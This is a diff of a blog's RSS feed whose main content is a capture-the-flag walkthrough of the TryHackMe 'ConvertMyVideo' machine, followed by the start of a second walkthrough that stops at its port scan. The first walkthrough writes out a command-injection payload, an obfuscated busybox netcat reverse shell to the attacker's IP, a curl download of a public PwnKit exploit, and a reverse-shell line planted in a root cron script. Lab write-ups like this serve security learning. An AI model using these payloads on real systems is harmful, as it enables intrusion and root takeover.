@@ -1,137 +1,459 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Cron on Null Blog</title>
     <link>https://nvru.github.io/tags/cron/</link>
     <description>Recent content in Cron on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Sun, 15 Nov 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/cron/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Sun, 15 Nov 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/cron/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>ConvertMyVideo - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/thm/convertmyvideo/</link>
       <pubDate>Sun, 15 Nov 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/thm/convertmyvideo/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform&lt;/strong&gt;: &lt;code&gt;TryHackMe&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty&lt;/strong&gt;: &lt;code&gt;Medium&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS&lt;/strong&gt;: &lt;code&gt;Linux&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP&lt;/strong&gt;: &lt;code&gt;192.168.147.6&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP&lt;/strong&gt;: &lt;code&gt;10.130.173.90&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to exploit a command injection vulnerability in the web application to gain initial access, then enumerate the system to identify privilege escalation paths and ultimately obtain root access.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;p&gt;I started with a full port scan using RustScan and Nmap&amp;rsquo;s default scripts and version detection.&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.130.173.90 -b &lt;span style=&#34;color:#ae81ff&#34;&gt;500&lt;/span&gt; -- -sC -sV -A -oN nmap/init
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     syn-ack OpenSSH 7.6p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ssh-hostkey:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   2048 65:1b:fc:74:10:39:df:dd:d0:2d:f0:53:1c:eb:6d:ec (RSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   256 c4:28:04:a5:c3:b9:6a:95:5a:4d:7a:6e:46:e2:14:db (ECDSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  256 ba:07:bb:cd:42:4a:f2:93:d1:05:d0:b3:4c:b1:d9:b1 (ED25519)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    syn-ack Apache httpd 2.4.29 ((Ubuntu))
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| http-methods:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  Supported Methods: GET HEAD POST OPTIONS
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: Site doesn&amp;#39;t have a title (text/html; charset=UTF-8).
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-server-header: Apache/2.4.29 (Ubuntu)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The target exposed two services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the ConvertMyVideo machine (Linux).</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform</strong>: <code>TryHackMe</code></li>
+<li><strong>Difficulty</strong>: <code>Medium</code></li>
+<li><strong>OS</strong>: <code>Linux</code></li>
+<li><strong>Attacker IP</strong>: <code>192.168.147.6</code></li>
+<li><strong>Target Machine IP</strong>: <code>10.130.173.90</code></li>
+</ul>
+<p>The objective was to exploit a command injection vulnerability in the web application to gain initial access, then enumerate the system to identify privilege escalation paths and ultimately obtain root access.</p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<p>I started with a full port scan using RustScan and Nmap&rsquo;s default scripts and version detection.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.130.173.90 -b <span style="color:#ae81ff">500</span> -- -sC -sV -A -oN nmap/init
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE REASON  VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     syn-ack OpenSSH 7.6p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)
+</span></span><span style="display:flex;"><span>| ssh-hostkey:
+</span></span><span style="display:flex;"><span>|   2048 65:1b:fc:74:10:39:df:dd:d0:2d:f0:53:1c:eb:6d:ec (RSA)
+</span></span><span style="display:flex;"><span>|   256 c4:28:04:a5:c3:b9:6a:95:5a:4d:7a:6e:46:e2:14:db (ECDSA)
+</span></span><span style="display:flex;"><span>|_  256 ba:07:bb:cd:42:4a:f2:93:d1:05:d0:b3:4c:b1:d9:b1 (ED25519)
+</span></span><span style="display:flex;"><span>80/tcp open  http    syn-ack Apache httpd 2.4.29 ((Ubuntu))
+</span></span><span style="display:flex;"><span>| http-methods:
+</span></span><span style="display:flex;"><span>|_  Supported Methods: GET HEAD POST OPTIONS
+</span></span><span style="display:flex;"><span>|_http-title: Site doesn&#39;t have a title (text/html; charset=UTF-8).
+</span></span><span style="display:flex;"><span>|_http-server-header: Apache/2.4.29 (Ubuntu)
+</span></span><span style="display:flex;"><span>Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+</span></span></code></pre></div><p>The target exposed two services:</p>
+<ul>
+<li><strong>22</strong> - SSH (OpenSSH 7.6p1)</li>
+<li><strong>80</strong> - HTTP (Apache 2.4.29)</li>
+</ul>
+<p>The web application was the most interesting attack surface, so I started enumerating it.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="http-enumeration">HTTP Enumeration</h3>
+<p>Browsing to port <strong>80</strong> revealed a static-looking website.</p>
+<p><img alt="Website" loading="lazy" src="/images/thm/convertmyvideo/http.png"></p>
+<p>I inspected the page source, but nothing particularly interesting appeared.</p>
+<p><img alt="HTTP source" loading="lazy" src="/images/thm/convertmyvideo/http_src.png"></p>
+<p>The application contained a text box where users could submit a YouTube video ID. The application would then check the provided ID against YouTube.</p>
+<p>This functionality caught my attention because the application appeared to process user-controlled input on the server.</p>
+<h3 id="testing-the-video-id-functionality">Testing the Video ID Functionality</h3>
+<p>I first changed the URL used by the application to point to my own machine to see whether the server would actually make an external request.</p>
+<p>I used tcpdump to monitor incoming traffic on my VPN interface.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo tcpdump -i tun0 -v
+</span></span></code></pre></div><p>The request successfully reached my machine.</p>
+<p><img alt="TCPDump" loading="lazy" src="/images/thm/convertmyvideo/tcpdump.png"></p>
+<p>Based on the errors returned by the application, I suspected that it was using <strong>yt-dlp</strong> to retrieve information about the submitted YouTube video.</p>
+<p>Before investigating this further, I decided to enumerate the rest of the website.</p>
+<h3 id="nikto">Nikto</h3>
+<p>I ran Nikto against the web server.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nikto -h http://10.130.173.90/
+</span></span></code></pre></div><p>It didn&rsquo;t identify anything particularly useful.</p>
+<h3 id="directory-brute-forcing">Directory Brute Forcing</h3>
+<p>Next, I used ffuf to discover hidden directories and files.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ffuf -u http://10.130.173.90/FUZZ -w /usr/share/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt -e php,html,js,bak,py,xml,txt -ac -c
+</span></span></code></pre></div><p>The scan revealed an <code>/admin</code> directory.</p>
+<p><img alt="Admin directory" loading="lazy" src="/images/thm/convertmyvideo/dir_brute.png"></p>
+<p>Visiting it presented a password prompt.</p>
+<p><img alt="Admin password prompt" loading="lazy" src="/images/thm/convertmyvideo/need_creds.png"></p>
+<p>At this point, I had two possible directions:</p>
+<ul>
+<li>Investigate the authentication mechanism and attempt to find valid credentials.</li>
+<li>Continue investigating the suspected yt-dlp functionality.</li>
+</ul>
+<p>I decided to focus on the second option because the error messages suggested that the application might be vulnerable to command injection.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h3 id="yt-dlp-command-injection">yt-dlp Command Injection</h3>
+<p>After some testing, I managed to confirm command injection through the video ID functionality.</p>
+<p>The following payload successfully executed a command:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>;id;
+</span></span></code></pre></div><p><img alt="Command injection" loading="lazy" src="/images/thm/convertmyvideo/command_inject.png"></p>
+<p>With command execution confirmed, I started exploring the application&rsquo;s directory.</p>
+<p>Running <code>ls</code> inside the admin directory revealed the flag.</p>
+<p><img alt="Flag" loading="lazy" src="/images/thm/convertmyvideo/fnd_flag.png"></p>
+<h3 id="getting-a-reverse-shell">Getting a Reverse Shell</h3>
+<p>After confirming command execution, I tried different approaches to obtain an interactive shell.</p>
+<p>BusyBox was available on the target and worked successfully.</p>
+<p>I used the following payload to establish a reverse shell:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>;busybox<span style="color:#e6db74">${</span>IFS<span style="color:#e6db74">}</span>nc<span style="color:#e6db74">${</span>IFS<span style="color:#e6db74">}</span>192.168.147.6<span style="color:#e6db74">${</span>IFS<span style="color:#e6db74">}</span>9001<span style="color:#e6db74">${</span>IFS<span style="color:#e6db74">}</span>-e<span style="color:#e6db74">${</span>IFS<span style="color:#e6db74">}</span>sh;
+</span></span></code></pre></div><p><img alt="Reverse shell" loading="lazy" src="/images/thm/convertmyvideo/rev_shell.png"></p>
+<p>With the reverse connection established, I had initial access to the machine.</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="enumerating-the-admin-directory">Enumerating the Admin Directory</h3>
+<p>With a working shell, I returned to the admin directory to investigate the password prompt discovered earlier.</p>
+<p>This time, I found a <code>.htpasswd</code> file containing credentials used by the web application.</p>
+<p><img alt="Found credentials" loading="lazy" src="/images/thm/convertmyvideo/fnd_creds.png"></p>
+<p>I saved the hash locally and attempted to crack it using Hashcat.</p>
+<h3 id="cracking-the-password">Cracking the Password</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>hashcat misc/hash /usr/share/seclists/Passwords/Leaked-Databases/rockyou-75.txt
+</span></span></code></pre></div><p>The password was successfully recovered:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>REDACTED
+</span></span></code></pre></div><p><img alt="Cracked password" loading="lazy" src="/images/thm/convertmyvideo/crack.png"></p>
+<p>However, trying these credentials for the available users didn&rsquo;t work.</p>
+<h3 id="user-enumeration">User Enumeration</h3>
+<p>I checked the available users on the system.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/passwd | grep sh$
+</span></span></code></pre></div><p>The enumeration revealed another user named <code>dmv</code>.</p>
+<p><img alt="DMV user" loading="lazy" src="/images/thm/convertmyvideo/dmv_user.png"></p>
+<p>I also tried the recovered password against the other available accounts, including <code>root</code> and <code>www-data</code>, but none of these attempts worked.</p>
+<p><img alt="DMV authentication failed" loading="lazy" src="/images/thm/convertmyvideo/no_dmv.png"></p>
+<p><img alt="Root authentication failed" loading="lazy" src="/images/thm/convertmyvideo/no_root.png"></p>
+<p><img alt="www-data authentication failed" loading="lazy" src="/images/thm/convertmyvideo/no_www_data.png"></p>
+<p>The recovered password therefore didn&rsquo;t provide a direct route to another account.</p>
+<hr>
+<h3 id="method-1-pwnkit-cve-2021-4034">Method 1: PwnKit (CVE-2021-4034)</h3>
+<p>I continued looking for binaries with the SUID bit set.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -perm -4000 -ls 2&gt;/dev/null
+</span></span></code></pre></div><p>Among the results, I found <code>pkexec</code>.</p>
+<p><img alt="SUID binaries" loading="lazy" src="/images/thm/convertmyvideo/suid_fnd.png"></p>
+<h4 id="identifying-the-pkexec-version">Identifying the pkexec Version</h4>
+<p>I checked the installed version of pkexec.</p>
+<p>The system was running version <strong>0.105</strong>.</p>
+<p><img alt="pkexec version" loading="lazy" src="/images/thm/convertmyvideo/pkexec_version.png"></p>
+<p>This was interesting because older versions of PolicyKit&rsquo;s <code>pkexec</code> are affected by <strong>CVE-2021-4034</strong>, commonly known as PwnKit.</p>
+<h4 id="exploiting-pwnkit">Exploiting PwnKit</h4>
+<p>After identifying the potentially vulnerable version, I decided to investigate PwnKit as a privilege escalation path.</p>
+<p>I downloaded the public PoC from the following repository:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -fsSL https://raw.githubusercontent.com/ly4k/PwnKit/main/PwnKit -o PwnKit
+</span></span></code></pre></div><p>I then transferred the binary to the target and executed it.</p>
+<p><img alt="PwnKit" loading="lazy" src="/images/thm/convertmyvideo/exploit.png"></p>
+<p>The exploit worked successfully, granting me <strong>root access</strong> to the machine.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>whoami
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>root
+</span></span></code></pre></div><p><img alt="Root shell" loading="lazy" src="/images/thm/convertmyvideo/root.png"></p>
+<hr>
+<h3 id="method-2-abusing-a-root-cron-job">Method 2: Abusing a Root Cron Job</h3>
+<p>I also decided to investigate another possible privilege escalation path instead of relying only on PwnKit.</p>
+<p>I downloaded and transferred <strong>pspy</strong> to the target. It is a tool that allows monitoring processes without requiring root privileges.</p>
+<p>Repository: <a href="https://github.com/dominicbreuker/pspy">https://github.com/dominicbreuker/pspy</a></p>
+<h4 id="monitoring-processes-with-pspy">Monitoring Processes with pspy</h4>
+<p>I let pspy run for some time while monitoring the processes executed on the machine.</p>
+<p><img alt="pspy" loading="lazy" src="/images/thm/convertmyvideo/pspy.png"></p>
+<p>During the monitoring, I noticed that a script named <code>clean.sh</code> was being executed as <strong>root</strong> through a cron job.</p>
+<p>This was particularly interesting, so I investigated the script and its permissions.</p>
+<h4 id="exploiting-cleansh">Exploiting clean.sh</h4>
+<p>I discovered that I could modify <code>clean.sh</code>. Since it was executed by root, I could use it to obtain a root shell.</p>
+<p>I added the following reverse shell command to the script:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>busybox nc 192.168.147.6 <span style="color:#ae81ff">9004</span> -e /bin/bash
+</span></span></code></pre></div><p><img alt="clean.sh" loading="lazy" src="/images/thm/convertmyvideo/clean_sh.png"></p>
+<p>On my attacker machine, I started a listener on port <strong>9004</strong>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nc -lnvp <span style="color:#ae81ff">9004</span>
+</span></span></code></pre></div><p>Once the cron job executed <code>clean.sh</code>, the reverse shell connected back to my machine.</p>
+<p><img alt="Root shell through cron" loading="lazy" src="/images/thm/convertmyvideo/root_shell.png"></p>
+<p>The connection provided a shell running as <strong>root</strong>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>whoami
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>root
+</span></span></code></pre></div><p>This confirmed a second successful privilege escalation path through the root-executed cron job.</p>
+<hr>
+<h2 id="conclusion">Conclusion</h2>
+<p>The initial foothold came from a command injection vulnerability in the application&rsquo;s YouTube video processing functionality.</p>
+<p>After obtaining a reverse shell, I enumerated the system and discovered two independent privilege escalation paths:</p>
+<ol>
+<li><strong>PwnKit (CVE-2021-4034):</strong> Identified an outdated <code>pkexec</code> installation and successfully exploited it to obtain root access.</li>
+<li><strong>Cron Job Abuse:</strong> Used pspy to discover that <code>clean.sh</code> was executed as root, then modified the script to obtain another root reverse shell.</li>
+</ol>
+<p>Both methods successfully provided root access to the target.</p>
+]]></content:encoded>
     </item>
-    
     <item>
       <title>Chinese - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/chinese/</link>
       <pubDate>Sat, 14 Nov 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/chinese/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform&lt;/strong&gt;: &lt;code&gt;HackMyVm&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; &lt;code&gt;Easy&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS&lt;/strong&gt;: &lt;code&gt;Windows&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;192.168.155.142&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;192.168.155.52&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify the exposed services, gain initial access by abusing a vulnerable Drupal 7 installation with Drupalgeddon2, and escalate privileges by modifying a root-owned script executed periodically by cron.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 192.168.155.52 -b &lt;span style=&#34;color:#ae81ff&#34;&gt;500&lt;/span&gt; -- -sC -sV -A -oN nmap/init
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT      STATE SERVICE REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp    open  ssh     syn-ack OpenSSH 6.7p1 Debian 5+deb8u4 (protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ssh-hostkey:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   1024 64:cb:cb:c4:71:64:07:91:29:a7:81:da:00:ca:cd:7d (DSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   2048 99:20:30:59:a7:03:9e:fa:9d:12:bb:39:64:54:0a:0b (RSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   256 6a:c9:ba:44:fc:d2:d5:b0:27:bf:f8:71:3b:23:2a:38 (ECDSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  256 cb:2c:93:2b:30:d2:03:25:f0:6b:84:c2:de:12:8d:09 (ED25519)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp    open  http    syn-ack Apache httpd 2.4.10 ((Debian))
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: Welcome to 192.168.226.134 | 192.168.226.134
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| http-robots.txt: 36 disallowed entries
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| /includes/ /misc/ /modules/ /profiles/ /scripts/
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| /themes/ /CHANGELOG.txt /cron.php /INSTALL.mysql.txt
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| /INSTALL.pgsql.txt /INSTALL.sqlite.txt /install.php /INSTALL.txt
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| /LICENSE.txt /MAINTAINERS.txt /update.php /UPGRADE.txt /xmlrpc.php
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| /admin/ /comment/reply/ /filter/tips/ /node/add/ /search/
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| /user/register/ /user/password/ /user/login/ /user/logout/ /?q=admin/
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| /?q=comment/reply/ /?q=filter/tips/ /?q=node/add/ /?q=search/
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_/?q=user/password/ /?q=user/register/ /?q=user/login/ /?q=user/logout/
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| http-methods:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  Supported Methods: GET HEAD POST OPTIONS
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-favicon: Unknown favicon MD5: CF2445DCB53A031C02F9B57E2199BC03
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-server-header: Apache/2.4.10 (Debian)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-generator: Drupal 7 (http://drupal.org)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;111/tcp   open  rpcbind syn-ack 2-4 (RPC #100000)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| rpcinfo:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   program version    port/proto  service
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   100000  2,3,4        111/tcp   rpcbind
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   100000  2,3,4        111/udp   rpcbind
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   100000  3,4          111/tcp6  rpcbind
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   100000  3,4          111/udp6  rpcbind
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   100024  1          34491/udp6  status
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   100024  1          35965/tcp6  status
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   100024  1          52659/tcp   status
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  100024  1          56479/udp   status
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;52659/tcp open  status  syn-ack 1 (RPC #100024)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
